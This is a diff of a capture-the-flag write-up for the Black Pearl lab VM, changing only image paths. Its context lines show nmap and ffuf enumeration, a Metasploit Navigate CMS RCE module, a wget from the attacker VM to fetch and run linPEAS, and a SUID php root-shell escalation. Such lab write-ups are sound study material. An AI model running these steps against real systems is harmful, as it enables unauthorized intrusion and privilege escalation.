@@ -10,7 +10,7 @@ The VM must first be imported into your hypervisor. I used VirtualBox. <br>
 
 Start the victim VM, log in using provided credentials in **root password.txt** and grab its IP address using the command **ifconfig**.
 
-![BP_IP](../Images/PEH_BP_victimIP.PNG)
+![BP_IP](../../Images/PEH_BP_victimIP.PNG)
 
 Ensure your attacker VM can reach this machine by **pinging** it.
 
@@ -53,7 +53,7 @@ Nmap done: 1 IP address (1 host up) scanned in 18.47 seconds
 
 The scan doesn't provide us much information other than the web server running on port 80. If we navigate to the web page `http://[VICTIM IP]:80/` we see a 'Welcome to nginx!' page:
 
-![BP_nginx](../Images/PEH_BP_nginx.PNG)
+![BP_nginx](../../Images/PEH_BP_nginx.PNG)
 
 I then use [dirb](https://www.kali.org/tools/dirb/) to discover any sub-directories on the site:
 ```
@@ -81,11 +81,11 @@ DOWNLOADED: 4612 - FOUND: 1
 
 Navigating to the **/secret** directory in our web browser prompts a file download:
 
-![BP_secret](../Images/PEH_BP_secret.PNG)
+![BP_secret](../../Images/PEH_BP_secret.PNG)
 
 Now I began analyzing the file using the **file** and **cat** commands:
 
-![BP_secFile](../Images/PEH_BP_secFile.PNG)
+![BP_secFile](../../Images/PEH_BP_secFile.PNG)
 
 Now we see that we've fallen down a mini rabbit hole, but at least we're told that directory busting the site will not help.
 
@@ -111,7 +111,7 @@ Looking closely, we can see a webmaster address pointing to the **blackpearl.tcm
 
 After opening a new browser window, we can navigate to the newly discovered domain: **http://blackpearl.tcm**:
 
-![BP_domain](../Images/PEH_BP_bpDomain.PNG)
+![BP_domain](../../Images/PEH_BP_bpDomain.PNG)
 
 I tried once again to try directory busting against this new site via dirb, but it didn't provide any results. However, using **ffuf** for this task gave us a new directory to inspect.
 
@@ -121,14 +121,14 @@ ffuf -w /usr/share/wordlists/dirbuster/directory-list-lowercase-2.3-medium.txt:F
 navigate                [Status: 301, Size: 185, Words: 6, Lines: 8, Duration: 2ms]
 ```
 
-![BP_nav](../Images/PEH_BP_navigate.PNG)
+![BP_nav](../../Images/PEH_BP_navigate.PNG)
 
 Now we can see the Navigate CMS v2.8 running here.
 
 ## Gaining a Foothold
 I started by using **searchsploit** to find any possible exploits against Navigate CMS:
 
-![BP_searchsploit](../Images/PEH_BP_searchsploit.PNG)
+![BP_searchsploit](../../Images/PEH_BP_searchsploit.PNG)
 
 I chose to use the **Unauthenticated Remote Code Execution** exploit, `use exploit/multi/http/navigate_cms_rce`.
 
@@ -142,11 +142,11 @@ VHOST -> blackpearl.tcm
 
 Now we can **run** the exploit:
 
-![BP_exploit](../Images/PEH_BP_exploit.PNG)
+![BP_exploit](../../Images/PEH_BP_exploit.PNG)
 
 To get a shell on the victim VM, use the meterpreter command **shell**:
 
-![BP_userShell](../Images/PEH_BP_userShell.PNG)
+![BP_userShell](../../Images/PEH_BP_userShell.PNG)
 
 Now we have user-level access on this machine!
 
@@ -157,7 +157,7 @@ I used [this site](https://wiki.zacheller.dev/pentest/privilege-escalation/spawn
 
 Starting from the top of the list, we can try to use python, but we must first confirm python is installed on the machine using **which python**. After that we can use python to spawn a shell.
 
-![BP_TTY](../Images/PEH_BP_pyTTY.PNG)
+![BP_TTY](../../Images/PEH_BP_pyTTY.PNG)
 
 We can start enumerating the machine for possible paths of privilege escalation. However, easy wins such as `history` and `sudo -l` didn't provide any findings.
 
@@ -167,7 +167,7 @@ Spin up a web server on your attacker VM to serve this file: `python -m http.ser
 
 We can have the victim VM download the linPEAS script from our attacker with **wget**: `wget http://[ATTACKER VM IP]/path/to/linpeas.sh`
 
-![BP_linPEAS_download](../Images/PEH_BP_linPEAS_Download.PNG)
+![BP_linPEAS_download](../../Images/PEH_BP_linPEAS_Download.PNG)
 
 On the victim VM, change linPEAS file permissions `chmod u+x linpeas.sh` and execute the script `./linpeas.sh`.
 
@@ -179,7 +179,7 @@ We can abuse **php7.3** to spawn a root shell using the command `/usr/bin/php7.3
 
 Once spawned, we can confirm our access using commands like `whoami` or `id`:
 
-![BP_root](../Images/PEH_BP_root.PNG)
+![BP_root](../../Images/PEH_BP_root.PNG)
 
 There is a flag in **/root/flag.txt**:
 
